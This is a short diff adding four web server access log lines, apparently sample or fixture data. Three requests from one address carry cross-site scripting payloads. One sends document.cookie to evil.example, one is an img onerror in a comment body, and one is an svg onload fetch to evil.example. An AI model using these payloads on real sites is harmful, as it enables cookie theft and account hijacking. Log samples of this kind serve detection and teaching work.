@@ -1,0 +1,4 @@
+198.51.100.30 - - [09/Dec/2026:11:01:10 +0000] "GET /search?q=running+shoes HTTP/1.1" 200 7342 "-" "Mozilla/5.0"
+203.0.113.45 - - [09/Dec/2026:11:01:52 +0000] "GET /search?q=%3Cscript%3Edocument.location%3D%27http://evil.example/c?%27%2Bdocument.cookie%3C/script%3E HTTP/1.1" 200 7410 "-" "Mozilla/5.0"
+203.0.113.45 - - [09/Dec/2026:11:02:05 +0000] "POST /comments HTTP/1.1" 201 88 "body=<img src=x onerror=alert(1)>" "Mozilla/5.0"
+203.0.113.45 - - [09/Dec/2026:11:02:19 +0000] "GET /profile?name=%22%3E%3Csvg/onload=fetch(%27//evil.example%27)%3E HTTP/1.1" 200 3011 "-" "Mozilla/5.0"
